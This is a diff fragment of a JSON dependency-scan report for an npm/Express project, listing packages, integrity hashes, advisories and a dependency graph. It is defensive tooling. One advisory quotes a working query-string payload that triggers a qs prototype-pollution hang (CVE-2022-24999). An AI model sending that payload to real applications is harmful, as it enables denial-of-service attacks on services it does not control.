+                        "value": "96542c30b4940d43d3e388ddad4fcedfbaa59e27e2b433fe670ae699972848ac8b2afb59c69c95d27dbf6c3fcde2d040019fe024475953b28cadaa0ad7e5d802"
+                    }
+                },
+                "authors": "Douglas Christopher Wilson <doug@somethingdoug.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "a11b26d85066c32dca30cb0f845887c1089a6236f6866020a5ed9df79028503b",
+            "name": "qs",
+            "version": "6.5.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 438,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "bfd09e4209637858"
+                }
+            ],
+            "licenses": [
+                "BSD-3-Clause"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/qs@6.5.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "6.14.0",
+                "latest_version_created_at": "2025-01-14T18:02:18.697Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/qs/-/qs-6.5.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "791ce1acdd5648835808309baf3efdeb3dfb2ce7b79b9b665bb4507faa019edba4006d679a8bc9be19f01c744c01f7a822d7359b61e4d36584476690fe2aacf8"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [
+                "6.2.4",
+                "6.3.3",
+                "6.4.1",
+                "6.5.3",
+                "6.6.1",
+                "6.7.3",
+                "6.8.3",
+                "6.9.7",
+                "6.10.3"
+            ],
+            "advisories": [
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:qs:6.5.1:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "qs vulnerable to Prototype Pollution\nqs before 6.10.3 allows attackers to cause a Node process hang because an `__ proto__` key can be used. In many typical web framework use cases, an unauthenticated remote attacker can place the attack payload in the query string of the URL that is used to visit the application, such as `a[__proto__]=b&a[__proto__]&a[length]=100000000`. The fix was backported to qs 6.9.7, 6.8.3, 6.7.3, 6.6.1, 6.5.3, 6.4.1, 6.3.3, and 6.2.4.",
+                    "epss": 0.03115,
+                    "id": "CVE-2022-24999",
+                    "namespace": "npm",
+                    "percentile": 0.86308,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2022/11/GHSA-hrpp-h998-j3pp/GHSA-hrpp-h998-j3pp.json"
+                    ],
+                    "version_constraint": ">=6.10.0 <6.10.3 || >=6.9.0 <6.9.7 || >=6.8.0 <6.8.3 || >=6.7.0 <6.7.3 || >=6.6.0 <6.6.1 || >=6.5.0 <6.5.3 || >=6.4.0 <6.4.1 || >=6.3.0 <6.3.3 || >=0 <6.2.4",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "6.10.3",
+                        "6.9.7",
+                        "6.8.3",
+                        "6.7.3",
+                        "6.6.1",
+                        "6.5.3",
+                        "6.4.1",
+                        "6.3.3",
+                        "6.2.4"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "6.5.3",
+                        "upgrade_type": "patch",
+                        "breaking_change": false,
+                        "closest_safe_version": "6.5.3"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-1321"
+                    ],
+                    "cve_finding": "F390",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "b1709a188b2cad8f18a36160813c2d8455a7c7a912809aec65e0f8d9603e5e6f",
+            "name": "range-parser",
+            "version": "1.2.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 447,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "0564830f271cf912"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/range-parser@1.2.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.2.1",
+                "latest_version_created_at": "2019-05-11T00:27:37.805Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/range-parser/-/range-parser-1.2.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "1eb82cc7ea2baa8ca09e68456ca68713a736f7a27e1d30105e8c4417a80dba944e9a6189468cb37c6ddc700bdea8206bc2bff6cb143905577f1939796a03b04a"
+                    }
+                },
+                "authors": "TJ Holowaychuk <tj@vision-media.ca>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "3de116910959dc276cf2604029bba3bb2eeb82f06ad1d1346ca131e2cba5968a",
+            "name": "raw-body",
+            "version": "2.3.2",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 456,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "731d39b7f7e7e061"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/raw-body@2.3.2",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "3.0.1",
+                "latest_version_created_at": "2025-09-04T01:45:09.717Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/raw-body/-/raw-body-2.3.2.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "4acd03b01c6a2f10a64247c6e726b3621b5b5554c9a92f634ec646da586b370ab33a4d92502ecefcd07f33ffc290406ab2bb6694d80908f71c246b98485afa56"
+                    }
+                },
+                "authors": "Jonathan Ong <me@jongleberry.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "4cdb747e47e004c8cb48e7350b0bcc3a60502bfba26769db514205fe4c217583",
+            "name": "depd",
+            "version": "1.1.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 471,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "a12fa13294698174"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/depd@1.1.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.0.0",
+                "latest_version_created_at": "2018-10-26T17:52:55.936Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/depd/-/depd-1.1.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "26593dc6f9130c65f0662203ca833bfb702cbaf255a323a946ea6f115cbd9d7dd83b7fe2799c6196087c1a92cd67c018ec78ceeb2d98c293128757a386edee23"
+                    }
+                },
+                "authors": "Douglas Christopher Wilson <doug@somethingdoug.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "df37272ba6d49ffb7a6f9cd3461cd8ea90c820135c697719c2565da0550f6f01",
+            "name": "http-errors",
+            "version": "1.6.2",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 480,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "e967ed964b21fffd"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/http-errors@1.6.2",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.0.0",
+                "latest_version_created_at": "2021-12-18T03:30:42.140Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/http-errors/-/http-errors-1.6.2.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "4939d819c28c5cbf4219db697931672e680c4874d33502521f1882e031131ca7fddf8435eb41ede69963acd787db84b43bdc5437ef6fb03259759b64e63b3a5b"
+                    }
+                },
+                "authors": "Jonathan Ong <me@jongleberry.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "46d8f20c1da8dc1cddf7b419bb4aaf6440896e4e5a838c25ab6f0576a08a3eaf",
+            "name": "setprototypeof",
+            "version": "1.0.3",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 495,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "aa3e34103b92fa9c"
+                }
+            ],
+            "licenses": [
+                "ISC"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/setprototypeof@1.0.3",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.2.0",
+                "latest_version_created_at": "2019-07-18T04:49:56.614Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/setprototypeof/-/setprototypeof-1.0.3.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "f63a6149fdd46c8829397fd12af5f4da2c3facdd9329dbac9ec3e919f3bfae472caddf8846a80765be151a798bd02ca7a6cf0d8f684de39c2c8b7d01ceb1c323"
+                    }
+                },
+                "authors": "Wes Todd"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "b2504618aefcaf2d494eedd2d0ebeafb906c39c67f15ff9cb2270a1b5424d0cb",
+            "name": "safe-buffer",
+            "version": "5.1.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 501,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "cdcb5ffd2f0b4a32"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/safe-buffer@5.1.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "5.2.1",
+                "latest_version_created_at": "2020-05-10T16:37:30.776Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/safe-buffer/-/safe-buffer-5.1.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "90abcd267e8c9bdde001ccd654983bc07fb019858dac31dd5afa54987c84b200ad230c28ddba8fb55e2d479b6e3da5214cea3f92f855c1df17c303a59466246e"
+                    }
+                },
+                "authors": "Feross Aboukhadijeh <feross@feross.org>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "51871a2e6931112aec8d6b11f137b80b79b1e7bb0a00f8b9d4fd23ea42789016",
+            "name": "send",
+            "version": "0.16.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 507,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "cf3987a54e2a767d"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/send@0.16.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.2.0",
+                "latest_version_created_at": "2025-03-27T01:39:13.103Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/send/-/send-0.16.0.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "5bcd5ce81c462962e4655a2c104532df408a5d54780a309abe25b3538bc4ea5c61cf5fefa246fb6fa3866e7963fa13c40943c1cefd625d3c918edea8a5146c76"
+                    }
+                },
+                "authors": "TJ Holowaychuk <tj@vision-media.ca>"
+            },
+            "safe_versions": [
+                "0.19.0"
+            ],
+            "advisories": [
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:send:0.16.0:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "send vulnerable to template injection that can lead to XSS\n### Impact\n\npassing untrusted user input - even after sanitizing it - to `SendStream.redirect()` may execute untrusted code\n\n### Patches\n\nthis issue is patched in send 0.19.0\n\n### Workarounds\n\nusers are encouraged to upgrade to the patched version of express, but otherwise can workaround this issue by making sure any untrusted inputs are safe, ideally by validating them against an explicit allowlist\n\n### Details\n\nsuccessful exploitation of this vector requires the following:\n\n1. The attacker MUST control the input to response.redirect()\n1. express MUST NOT redirect before the template appears\n1. the browser MUST NOT complete redirection before:\n1. the user MUST click on the link in the template\n",
+                    "epss": 0.00095,
+                    "id": "CVE-2024-43799",
+                    "namespace": "npm",
+                    "percentile": 0.27147,
+                    "severity": "Low",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2024/09/GHSA-m6fv-jmcg-4jfg/GHSA-m6fv-jmcg-4jfg.json"
+                    ],
+                    "version_constraint": ">=0 <0.19.0",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "0.19.0"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "0.19.0",
+                        "upgrade_type": "minor",
+                        "breaking_change": false,
+                        "closest_safe_version": "0.19.0"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:N/VI:N/VA:N/SC:L/SI:L/SA:L/E:U",
+                    "cwe_ids": [
+                        "CWE-79"
+                    ],
+                    "cve_finding": "F425",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "fa1f5b3949813cd13f641587600257996385dfbcd2f35cfa83c01b93533ef04e",
+            "name": "serve-static",
+            "version": "1.13.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 531,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "d2c1899d8cfe84ad"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/serve-static@1.13.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.2.0",
+                "latest_version_created_at": "2025-03-28T00:38:59.780Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/serve-static/-/serve-static-1.13.0.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "484b2e72852f0285cb4cbce76f23540b0e5583feea685c843594084c3c095af18b62e461c3e8480d55c414669ac9766299ab604310d181c26f7bd2a9eab66aab"
+                    }
+                },
+                "authors": "Douglas Christopher Wilson <doug@somethingdoug.com>"
+            },
+            "safe_versions": [
+                "1.16.0",
+                "2.1.0"
+            ],
+            "advisories": [
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:serve-static:1.13.0:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "serve-static vulnerable to template injection that can lead to XSS\n### Impact\n\npassing untrusted user input - even after sanitizing it - to `redirect()` may execute untrusted code\n\n### Patches\n\nthis issue is patched in serve-static 1.16.0\n\n### Workarounds\n\nusers are encouraged to upgrade to the patched version of express, but otherwise can workaround this issue by making sure any untrusted inputs are safe, ideally by validating them against an explicit allowlist\n\n### Details\n\nsuccessful exploitation of this vector requires the following:\n\n1. The attacker MUST control the input to response.redirect()\n1. express MUST NOT redirect before the template appears\n1. the browser MUST NOT complete redirection before:\n1. the user MUST click on the link in the template\n",
+                    "epss": 0.0028,
+                    "id": "CVE-2024-43800",
+                    "namespace": "npm",
+                    "percentile": 0.51078,
+                    "severity": "Low",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2024/09/GHSA-cm22-4g7w-348p/GHSA-cm22-4g7w-348p.json"
+                    ],
+                    "version_constraint": ">=0 <1.16.0 || >=2.0.0 <2.1.0",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "1.16.0",
+                        "2.1.0"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "1.16.0",
+                        "upgrade_type": "minor",
+                        "breaking_change": false,
+                        "closest_safe_version": "1.16.0"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:N/VI:N/VA:N/SC:L/SI:L/SA:L/E:U",
+                    "cwe_ids": [
+                        "CWE-79"
+                    ],
+                    "cve_finding": "F425",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "b69db207ae3dbe9b0407d69edbe028f304d4f5ab8ad0fa5c5c43b016d202aa4a",
+            "name": "setprototypeof",
+            "version": "1.1.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 546,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "92512ceb5ee9f002"
+                }
+            ],
+            "licenses": [
+                "ISC"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/setprototypeof@1.1.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.2.0",
+                "latest_version_created_at": "2019-07-18T04:49:56.614Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/setprototypeof/-/setprototypeof-1.1.0.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "06f13f4f0a595f8157131c4ec59c9119042feb9d4c4b09962991aabe63dc4488c3a96b9bebb9132ae20cc78ddc659ad2fdc041cf005c3435a8171b765c4148a5"
+                    }
+                },
+                "authors": "Wes Todd"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "dbb5c89ba37940e4f13ac9531f5e3321ac417cb552ae712834fa41dcab0515c3",
+            "name": "statuses",
+            "version": "1.3.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 552,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "dd7422cc5e1b70df"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/statuses@1.3.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.0.2",
+                "latest_version_created_at": "2025-06-06T19:56:01.385Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/statuses/-/statuses-1.3.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "c2e4c23c694938d93f6b592a6787d0336fbdd3c942edf6bb9cf6294c2d44867bea2d7fc82026de3f5399183b40dfbe2dae94aaebc62e6ca50ca3ca1184de3aca"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "9696dba118afa30fa6b602829fb52756fcda662bcd732395c10c5947f8c90550",
+            "name": "type-is",
+            "version": "1.6.18",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 561,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "58b66ecf203a2719"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/type-is@1.6.18",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.0.1",
+                "latest_version_created_at": "2025-03-27T01:20:01.576Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/type-is/-/type-is-1.6.18.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "4e444aafdb144f1107f0c75fb8248fed58b3272cd134c8e3d89d9da3626bdcaca6e7df0955d124b2eccf4029e514f5b8932f50fa203e99af411a6d3a5d0072f2"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "03b9af6bd191e20dee8f824d2398d9b78a46961d56b94c61fe8c31f6209c2a04",
+            "name": "unpipe",
+            "version": "1.0.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 574,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "2f483b91254216e4"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/unpipe@1.0.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.0.0",
+                "latest_version_created_at": "2015-06-14T20:30:19.934Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/unpipe/-/unpipe-1.0.0.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "a63cb66d8852b2e7f05a52b03dcfa5ddc37bfb0b8994aeaecf461d2443a54036e5ea3a3f6253e2e266fc6a0524542f0117b57c36ecdec8f36a464b00de1ced29"
+                    }
+                },
+                "authors": "Douglas Christopher Wilson <doug@somethingdoug.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "01890708a248df752fc952e68da1a08e1bbec75edd54ff5598808dc1fe477aca",
+            "name": "utils-merge",
+            "version": "1.0.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 583,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "22cafbbd0bf72794"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/utils-merge@1.0.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.0.1",
+                "latest_version_created_at": "2017-09-20T00:18:39.692Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/utils-merge/-/utils-merge-1.0.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "a4c653bc8913d5df93146bc33aaa1d39c971d105a49208ba4dda1af200bc7df18002acfda733d36560326dbb071e8103ff3b4cb64bff5686136324a1527f3584"
+                    }
+                },
+                "authors": "Jared Hanson <jaredhanson@gmail.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "05a73caa8d5d50de6cd0c5ed6b89155f105ed3c3a45c573db7a256a17253e26b",
+            "name": "vary",
+            "version": "1.1.2",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 592,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "c18d85acdaea44d6"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/vary@1.1.2",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.1.2",
+                "latest_version_created_at": "2017-09-24T01:47:11.325Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/vary/-/vary-1.1.2.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "04d19b58b7ddd1e50f69b8645d4566d23f2ebaf444c93879a2f45afddca8c3f06a01b649c82fb97d4f88cd03b39802b362a6110084a8461750af778867f3d7aa"
+                    }
+                },
+                "authors": "Douglas Christopher Wilson <doug@somethingdoug.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        }
+    ],
+    "relationships": [
+        {
+            "from": "65ae7b67d282a395650b7012d20928912dd1ebbacc449c0f97d8e4b1481d999d@8ce3aa962841b4f8",
+            "to": [
+                "eeb789edf08bb8b2ae02c323b7e350102ad2e028719268198d5dcb6b225febec@408257d7fe3c2f6e",
+                "6cefccb14d420f383cfceb2b49754b2db4c51438542e633666a81d555543b094@8adc61777ad67fde",
+                "9a8346d3aa12f4f23a8cf1fd88acab900c532dcfdff755b687f0a1078642dbe9@1653ab9ab644c7a0",
+                "1c11f5d893d77b6d02690ff3f52d95733270da82e4ebe9bda10b0627d08763c7@3be0b98082e4c2d2",
+                "17e7559cb9d7104b62e0a104a2dc2aadbfc417b49be6ee7bd894973a1bd8ad6e@ab858eb350793f5d"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "84d8c96e76f5afb5b048321b248f1bc8bfaf95546a96638ef84920c0b88e04b5@daeba322735ba371",
+            "to": [
+                "6f89655816a7741750c48df2caa3223545e75312373229e5254fe7dc049bf894@c59da0c9b5d14962",
+                "1d4e775fd24115b1ee592c59fd03d14c8dace7924e8c947d1589144fe8905a46@ee63b319ab6d4259"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "eeb789edf08bb8b2ae02c323b7e350102ad2e028719268198d5dcb6b225febec@408257d7fe3c2f6e",
+            "to": [
+                "02f98e7d30f97909be74a48b43f86ca6aa7fe258f25b67c82899c45545bc5d0e@df04021bd4f4d896"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "a9a14cacc8a21fd8855e20fa5ad5836bd85d272c92052e66c40de942acb55f50@f4720b02f062d505",
+            "to": [
+                "315a670b7660c3a38738c8d11dfea43c1f756c6226ea75e58ed2622519f8ab6b@31e0f9f53268ef8a",
+                "ea6a07ca7b34c8602941007783dc82352fd5750fa12e1df48678d0a921c7f013@92e5f4c2da265b19",
+                "37ad3884aa5df680662b789f060b8b07de28aef5eee24fd74aa3e08fa9affe33@07917fea7b034d94",
+                "8ed86529e75cf6a477bd673fb413adaec2e2456030b045e608a226728390617e@c006d1ac84ecdeb6",
+                "e262dd9221563dbc20eaf66ee34f0433c19402974fe55cb86b69a794ce24ff37@628bb2f83c55fabb",
+                "b0f6fd5c4f45056df6a38abbe9b0fe9b06eb849c97974999ca55179bed9e437d@e21c8553cf32206b",
+                "4fd358e5ce099ea5447a7d0328132aa07dd52272006d3aa46178720d5b2f3c99@08fbf01aa466b030",
+                "a11b26d85066c32dca30cb0f845887c1089a6236f6866020a5ed9df79028503b@bfd09e4209637858",
+                "3de116910959dc276cf2604029bba3bb2eeb82f06ad1d1346ca131e2cba5968a@731d39b7f7e7e061",
+                "9696dba118afa30fa6b602829fb52756fcda662bcd732395c10c5947f8c90550@58b66ecf203a2719"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "37ad3884aa5df680662b789f060b8b07de28aef5eee24fd74aa3e08fa9affe33@07917fea7b034d94",
+            "to": [
+                "759ff5a1b604cba3a5a9b7d5145762ac11469950b7fde8064db50938cabf3911@63481cfea9c9fc85"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "6cefccb14d420f383cfceb2b49754b2db4c51438542e633666a81d555543b094@8adc61777ad67fde",
+            "to": [
+                "84d8c96e76f5afb5b048321b248f1bc8bfaf95546a96638ef84920c0b88e04b5@daeba322735ba371",
+                "65972b32d56b8dac8ca18994d8b56fde7338dff031be8aadc28dcb42ba987202@8256c54565890ad8",
+                "a9a14cacc8a21fd8855e20fa5ad5836bd85d272c92052e66c40de942acb55f50@f4720b02f062d505",
+                "35c3189fb18890fd41a1d078daba78b8cd16a962f92ab24986e88aca298917ff@f21a330136209ff8",
+                "ea6a07ca7b34c8602941007783dc82352fd5750fa12e1df48678d0a921c7f013@92e5f4c2da265b19",
+                "8f3e030e627c50b38f59e25d6950a843c44fac626c48fa2cb8b0565a3881d58f@fcc72520b12fde55",
+                "7aa2eea13ef33e6700f396a963dda52c08c3c811602282cf4391ec17d540be41@93154158e107c054",
+                "37ad3884aa5df680662b789f060b8b07de28aef5eee24fd74aa3e08fa9affe33@07917fea7b034d94",
+                "8ed86529e75cf6a477bd673fb413adaec2e2456030b045e608a226728390617e@c006d1ac84ecdeb6",
+                "26cd6fa60a11a91f48cc294215079e7a022f19c8e11e55fbd87bcfd853a2fb49@c2f8c932efbcf263",
+                "ef06fc86dc25ba97fd0edd138f45939907f19780413c3148c035ac0fc31fbb1d@36411fbe9f4f071c",
+                "818faf9fc3749e9684daa07b15e61b8a38de366bc066a73674965aef09d1c45b@10868775d9b1abcc",
+                "842bdf6ebb794b26eec0ee7f6a94aed0af942c315e64c45afa9675c5fee98302@2234d86856fdc4e5",
+                "38450b540bdf2c4f9882d6d42d48992c2a76c417e607242608c526c3bc2b08db@fd5e271ac4691fa7",
+                "be3d2fb487f17ade0611fea89dce3c1b8e7d9ba8ca6c99d40c6993d9ea8ed47e@daf717f667a3e5e3",
+                "21c6333924b3b70d94b6cbd55887f04f2ab28cc267f8802e858ebee2b354433d@05172ff66245a939",
+                "4fd358e5ce099ea5447a7d0328132aa07dd52272006d3aa46178720d5b2f3c99@08fbf01aa466b030",
+                "e95bd4f64cdf1091badd027c10ee7ef9fec8663f5e559cb40baa3c85565c846e@94b5f1960a3ee07a",
+                "643293e1b7f7b482ca538bdccb5476369efdbb30eed42461f5af49913ee27a58@bcb83f62f89f8e73",
+                "b60763bef2800c9ce265df6ebdcf10d8d561367fa8a761268ecad0e44904dcce@08fb60fc1551a328",
+                "a11b26d85066c32dca30cb0f845887c1089a6236f6866020a5ed9df79028503b@bfd09e4209637858",
+                "b1709a188b2cad8f18a36160813c2d8455a7c7a912809aec65e0f8d9603e5e6f@0564830f271cf912",
+                "b2504618aefcaf2d494eedd2d0ebeafb906c39c67f15ff9cb2270a1b5424d0cb@cdcb5ffd2f0b4a32",
+                "51871a2e6931112aec8d6b11f137b80b79b1e7bb0a00f8b9d4fd23ea42789016@cf3987a54e2a767d",
+                "fa1f5b3949813cd13f641587600257996385dfbcd2f35cfa83c01b93533ef04e@d2c1899d8cfe84ad",
